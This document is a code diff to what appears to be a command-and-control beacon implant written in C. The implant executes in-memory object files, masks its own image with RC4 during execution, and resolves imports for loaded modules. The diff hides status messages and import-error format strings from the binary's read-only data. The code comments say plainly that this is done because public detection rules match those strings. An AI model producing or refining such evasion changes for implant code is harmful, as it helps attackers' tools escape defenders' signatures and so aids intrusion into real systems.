@@ -22,6 +22,7 @@
 #include "syscalls.h"
 #include "sleepmask_bofwin.h"
 #include "bofpe_names.h"
+#include "lit.h"
 
 #define RELOC_ENDTABLE 0
 #define RELOC_ADDR64   1
@@ -1228,20 +1229,27 @@ BOOL command_inline_execute_object_parsed(char * objblob, int objlen, DWORD entr
 			}
 			else {
 #if defined(_M_X64) && defined(BOFWIN_ENABLE)
-				/* Phase 3 masked BOF window (13.11): a Win32-only BOF (no
-				 * ftable relocations) runs with the full beacon image +
-				 * tracked heap RC4-masked. Lazy gparms init mirrors
-				 * gen3_sleep; the nook setting is the same mask switch the
-				 * sleep path honours. Any decline (engine, threads,
-				 * watchdog) falls back to the plain unmasked call. */
+					/* Phase 3 masked BOF window (13.11): a Win32-only BOF (no
+					 * ftable relocations) runs with the full beacon image +
+					 * tracked heap RC4-masked. Lazy gparms init mirrors
+					 * gen3_sleep; the nook setting is the same mask switch the
+					 * sleep path honours. Any decline (engine, threads,
+					 * watchdog) falls back to the plain unmasked call.
+					 * The two lines go to the operator as before (the evasion
+					 * lab's live tools read them), but not out of .rdata. */
+					LIT(l_win_served, "bofwin window served");
+					LIT(l_win_declined, "bofwin window declined");
 					if (!beacon_api_used && conv == 0 &&
 					    setting_int(SETTING_GARGLE_NOOK) != 0 && threadcount == 0) {
 						if (gparms == NULL)
 							gargle_setup_parms(NULL, NULL, 0);
-						if (bofwin_window((void (*)(void *, int))inlinefunc, args, alen, 0))
-							command_shell_callback("bofwin window served", 20, CALLBACK_OUTPUT);
+						if (bofwin_window((void (*)(void *, int))inlinefunc, args, alen, 0)) {
+							LIT_PUT(msg, l_win_served);
+							command_shell_callback(msg, LIT_LEN(l_win_served), CALLBACK_OUTPUT);
+						}
 						else {
-							command_shell_callback("bofwin window declined", 22, CALLBACK_OUTPUT);
+							LIT_PUT(msg, l_win_declined);
+							command_shell_callback(msg, LIT_LEN(l_win_declined), CALLBACK_OUTPUT);
 							inlinefunc(args, alen);
 						}
 					}
@@ -1380,6 +1388,11 @@ static BOOL bofpe_relocate(char * base, SIZE_T image, IMAGE_NT_HEADERS * nt) {
 	return TRUE;
 }
 
+/* how an unresolved BOF-PE import is reported. Public rules key on both of
+ * these, so they are not text in the image (lit.h). */
+LIT(l_fmt_ordinal, "%s!#%lu");
+LIT(l_fmt_named, "%s!%s");
+
 static BOOL bofpe_imports(BOFF_FUNCTIONS * f, char * base, SIZE_T image, IMAGE_NT_HEADERS * nt) {
 	IMAGE_DATA_DIRECTORY dir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
 	IMAGE_IMPORT_DESCRIPTOR * desc;
@@ -1422,7 +1435,8 @@ static BOOL bofpe_imports(BOFF_FUNCTIONS * f, char * base, SIZE_T image, IMAGE_N
 				if (oft->u1.Ordinal & IMAGE_ORDINAL_FLAG) {
 					proc = (void *)f->GetProcAddress(mod, (LPCSTR)(oft->u1.Ordinal & 0xFFFF));
 					if (proc == NULL) {
-						post_error(0x52, "%s!#%lu", dllName, (unsigned long)(oft->u1.Ordinal & 0xFFFF));
+						LIT_PUT(fmt, l_fmt_ordinal);
+						post_error(0x52, fmt, dllName, (unsigned long)(oft->u1.Ordinal & 0xFFFF));
 						return FALSE;
 					}
 				}
@@ -1445,7 +1459,8 @@ static BOOL bofpe_imports(BOFF_FUNCTIONS * f, char * base, SIZE_T image, IMAGE_N
 						proc = (void *)f->GetProcAddress(mod, (char *)byName->Name);
 					}
 					if (proc == NULL) {
-						post_error(0x52, "%s!%s", dllName, (char *)byName->Name);
+						LIT_PUT(fmt, l_fmt_named);
+						post_error(0x52, fmt, dllName, (char *)byName->Name);
 						return FALSE;
 					}
 				}
